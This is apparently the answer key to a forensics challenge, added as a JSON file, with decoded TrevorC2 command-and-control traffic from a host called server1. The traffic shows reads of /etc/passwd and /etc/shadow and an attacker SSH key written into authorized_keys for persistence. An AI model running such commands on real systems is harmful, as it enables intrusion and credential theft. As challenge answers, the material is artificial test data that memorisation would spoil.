@@ -1,0 +1,239 @@
+{
+  "q7": "aa34042ac9c17b459b93c0d49c7124ea",
+  "q7_verify_frame_2770": "magic_hostname=server1",
+  "q8": "/etc/passwd",
+  "q9_events": [
+    [
+      3210,
+      "server1::::echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP4L46b5SCsXlizakO+iXIr2pjQ48dryUiX1tCGbzEUZ kali@kali' > /home/daffainfo/.ssh/authorized_keys"
+    ],
+    [
+      3299,
+      "server1::::mkdir /home/daffainfo/.ssh"
+    ],
+    [
+      3324,
+      "server1::::echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP4L46b5SCsXlizakO+iXIr2pjQ48dryUiX1tCGbzEUZ kali@kali' > /home/daffainfo/.ssh/authorized_keys"
+    ],
+    [
+      3379,
+      "server1::::cat /home/daffainfo/.ssh/authorized_keys"
+    ]
+  ],
+  "q10": "T1098.004",
+  "timeline": [
+    {
+      "frame": 2770,
+      "ts": 1768292925.352026,
+      "type": "guid",
+      "decoded": "magic_hostname=server1"
+    },
+    {
+      "frame": 2789,
+      "ts": 1768292927.5855536,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2813,
+      "ts": 1768292935.6279144,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2836,
+      "ts": 1768292943.2234688,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2859,
+      "ts": 1768292950.5982764,
+      "type": "oldcss",
+      "decoded": "server1::::cat /etc/passwd"
+    },
+    {
+      "frame": 2861,
+      "ts": 1768292950.6061125,
+      "type": "guid",
+      "decoded": "server1::::b'root:x:0:0:root:/root:/bin/bash\\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\\nsync:x:4:65534:sync:/bin:/bin/sync\\ngames:x:5:60:games:/usr/games:/usr/sbin/nologin\\nman:x:6:12:man:/var/cache/man:/usr/sbin/nologin\\nlp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin\\nmail:x:8:8:mail:/var/mail:/usr/sbin/nologin\\nnews:x:9:9:news:/var/spool/news:/usr/sbin/nologin\\nuucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin\\nproxy:x:13:13:proxy:/bin:/usr/sbin/nologin\\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\\nbackup:x:34:34:backup:/var/backups:/usr/sbin/nologin\\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\\n_apt:x:42:65534::/nonexistent:/usr/sbin/nologin\\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\\nsystemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin\\nsystemd-timesync:x:997:997:systemd Time Synchronization:/:/usr/sbin/nologin\\ndhcpcd:x:100:65534:DHCP Client Daemon,,,:/usr/lib/dhcpcd:/bin/false\\nmessagebus:x:101:102::/nonexistent:/usr/sbin/nologin\\nsystemd-resolve:x:992:992:systemd Resolver:/:/usr/sbin/nologin\\npollinate:x:102:1::/var/cache/pollinate:/bin/false\\npolkitd:x:991:991:User for polkitd:/:/usr/sbin/nologin\\nsyslog:x:103:104::/nonexistent:/usr/sbin/nologin\\nuuidd:x:104:105::/run/uuidd:/usr/sbin/nologin\\ntcpdump:x:105:107::/nonexistent:/usr/sbin/nologin\\ntss:x:106:108:TPM software stack,,,:/var/lib/tpm:/bin/false\\nlandscape:x:107:109::/var/lib/landscape:/usr/sbin/nologin\\nfwupd-refresh:x:989:989:Firmware update daemon:/var/lib/fwupd:/usr/sbin/nologin\\nusbmux:x:108:46:usbmux daemon,,,:/var/lib/usbmux:/usr/sbin/nologin\\nsshd:x:109:65534::/run/sshd:/usr/sbin/nologin\\ndaffainfo:x:1000:1000:daffainfo:/home/daffainfo:/bin/bash\\ndnsmasq:x:999:65534:dnsmasq:/var/lib/misc:/usr/sbin/nologin\\n'"
+    },
+    {
+      "frame": 2888,
+      "ts": 1768292964.6216002,
+      "type": "oldcss",
+      "decoded": "server1::::cat /etc/shadow"
+    },
+    {
+      "frame": 2890,
+      "ts": 1768292964.6270962,
+      "type": "guid",
+      "decoded": "server1::::b''"
+    },
+    {
+      "frame": 2920,
+      "ts": 1768292975.689401,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2937,
+      "ts": 1768292977.6965072,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2956,
+      "ts": 1768292981.705981,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2974,
+      "ts": 1768292984.9189332,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 2996,
+      "ts": 1768292988.9594386,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3016,
+      "ts": 1768292993.2246127,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3039,
+      "ts": 1768293001.2297926,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3062,
+      "ts": 1768293009.2376068,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3079,
+      "ts": 1768293011.250132,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3100,
+      "ts": 1768293019.2594335,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3117,
+      "ts": 1768293023.263761,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3136,
+      "ts": 1768293028.269132,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3153,
+      "ts": 1768293031.2783427,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3170,
+      "ts": 1768293033.2861829,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3188,
+      "ts": 1768293035.2992277,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3210,
+      "ts": 1768293042.3062465,
+      "type": "oldcss",
+      "decoded": "server1::::echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP4L46b5SCsXlizakO+iXIr2pjQ48dryUiX1tCGbzEUZ kali@kali' > /home/daffainfo/.ssh/authorized_keys"
+    },
+    {
+      "frame": 3212,
+      "ts": 1768293042.3112218,
+      "type": "guid",
+      "decoded": "server1::::b''"
+    },
+    {
+      "frame": 3237,
+      "ts": 1768293053.347877,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3256,
+      "ts": 1768293061.3535576,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3276,
+      "ts": 1768293068.3622825,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3299,
+      "ts": 1768293076.3696878,
+      "type": "oldcss",
+      "decoded": "server1::::mkdir /home/daffainfo/.ssh"
+    },
+    {
+      "frame": 3302,
+      "ts": 1768293076.3768663,
+      "type": "guid",
+      "decoded": "server1::::b''"
+    },
+    {
+      "frame": 3324,
+      "ts": 1768293085.3891666,
+      "type": "oldcss",
+      "decoded": "server1::::echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP4L46b5SCsXlizakO+iXIr2pjQ48dryUiX1tCGbzEUZ kali@kali' > /home/daffainfo/.ssh/authorized_keys"
+    },
+    {
+      "frame": 3326,
+      "ts": 1768293085.3925645,
+      "type": "guid",
+      "decoded": "server1::::b''"
+    },
+    {
+      "frame": 3361,
+      "ts": 1768293099.4141798,
+      "type": "oldcss",
+      "decoded": "nothing"
+    },
+    {
+      "frame": 3379,
+      "ts": 1768293103.418523,
+      "type": "oldcss",
+      "decoded": "server1::::cat /home/daffainfo/.ssh/authorized_keys"
+    },
+    {
+      "frame": 3381,
+      "ts": 1768293103.4241114,
+      "type": "guid",
+      "decoded": "server1::::b'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP4L46b5SCsXlizakO+iXIr2pjQ48dryUiX1tCGbzEUZ kali@kali\\n'"
+    }
+  ],
+  "agent_has_trevorc2": true,
+  "agent_frame": 2705,
+  "agent_request_frame": 2702
+}
